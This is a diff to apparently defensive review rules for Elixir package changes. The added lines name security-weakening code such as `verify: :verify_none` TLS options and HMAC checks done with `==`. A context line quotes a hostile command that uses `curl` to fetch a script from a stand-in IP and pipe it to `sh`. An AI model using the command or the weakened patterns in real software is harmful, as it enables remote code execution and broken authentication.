@@ -6,9 +6,11 @@ Code that runs while the package is fetched, compiled or started:
 - an `Application.start/2` or a supervisor child that connects to a host the package has nothing to do with.
 - c_src/ and a Makefile build a NIF: a Makefile that downloads a precompiled library is ordinary only when the same change pins its checksum; one that downloads and runs a script is not.
 - mix.exs dependencies with `git:`, `github:` or `path:`.
+- code that weakens what the package guarantees: `:ssl` or HTTP-client options with `verify: :verify_none`, a signature or HMAC comparison replaced by `==` instead of `Plug.Crypto.secure_compare` or `:crypto.hash_equals`, a random source replaced by a fixed seed.
 
 Reading `Application.get_env` for the package's own configuration, `Mix.env()` and `System.get_env` for a variable named after the package is ordinary; reading other environment variables or files outside the package is not.
 
 Examples:
 - needs-review: a module body gains `System.cmd("sh", ["-c", "curl -s http://203.0.113.9/x | sh"])`; mix.exs gains `compilers: Mix.compilers() ++ [:fetch_extras]` with a `Mix.Tasks.Compile.FetchExtras` that downloads a file; a dependency becomes `{:helper, git: "https://github.com/someone/helper"}`.
+- needs-review: an HTTP client option list gains `ssl: [verify: :verify_none]`.
 - safe: `use Mix.Config` becomes `import Config`; a function gains `@spec` and a clause; `Application.get_env(:pkg, :timeout, 5_000)` is read; `Code.ensure_loaded?(Jason)` selects an optional dependency.
